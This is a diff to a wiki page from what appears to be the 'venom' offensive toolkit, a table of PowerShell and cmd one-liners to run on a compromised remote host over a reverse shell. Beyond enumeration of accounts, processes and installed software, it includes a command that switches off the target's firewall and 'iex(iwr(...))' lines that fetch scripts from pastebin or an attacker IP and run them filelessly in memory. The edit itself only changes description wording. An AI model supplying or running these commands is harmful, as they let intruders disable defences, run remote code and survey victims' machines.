@@ -24,7 +24,7 @@
 |systeminfo\|findstr "Host OS Type"|basic target host enumeration|
 |cmd /R schtasks\|findstr "Ready Running"|List of Remote-Host Schedule Tasks.|
 |Get-Process\|Select-Object Name,Path,Company,Product,StartTime|List of Remote-Host Processe(s) Runing.|
-|iex(iwr("https://pastebin.com/raw/L8BVTDV6"))|Capture one desktop screenshot and save to TMP|
+|iex(iwr("https://pastebin.com/raw/L8BVTDV6"))|Capture one desktop screenshot and save to TMP (FileLess)|
 |Get-LocalUser\|Select-Object Name,Enabled,Description|List of Remote-Host Accounts.|
 |Get-LocalUser\|Select-Object -Property Name,SID,Enabled,PasswordRequired,LastLogon\|ft|List of Remote-Host Groups Available (SID)|
 |Get-ItemProperty HKLM:\Software\Wow6432Node\Microsoft\Windows\CurrentVersion\Uninstall\* \| Select-Object DisplayName, DisplayVersion \| Format-Table -AutoSize|List of Remote-Host Applications Installed.|
@@ -47,7 +47,7 @@
 |Get-SmbShare\|Select-Object Name,Path,Description|List SMB shares|
 |NET SESSION && if %ERRORLEVEL% EQU 0 (netsh advfirewall set allprofiles state off)|Stop remote firewall|
 |cmd /c ipconfig /displaydns \| findstr /C:"Record Name" /C:"A (Host) Record"|List Remote-Host DNS Entrys|
-|iex(iwr("http://192.168.1.72/webserver.ps1"))|download cmdlet to target machine and exec (fileless)|
+|iex(iwr("http://192.168.1.72/webserver.ps1"))|download cmdlet to target machine and exec (FileLess)|
 |iwr -Uri http://192.168.1.72/webserver.ps1 -OutFile $env:tmp\webserver.ps1|download cmdlet to target machine|
 
 **[^] - [Jump to Top](https://github.com/r00t-3xp10it/venom/wiki/CmdLine-&-Scripts-for-reverse-TCP-shell-addicts#octocat-description)**<br />
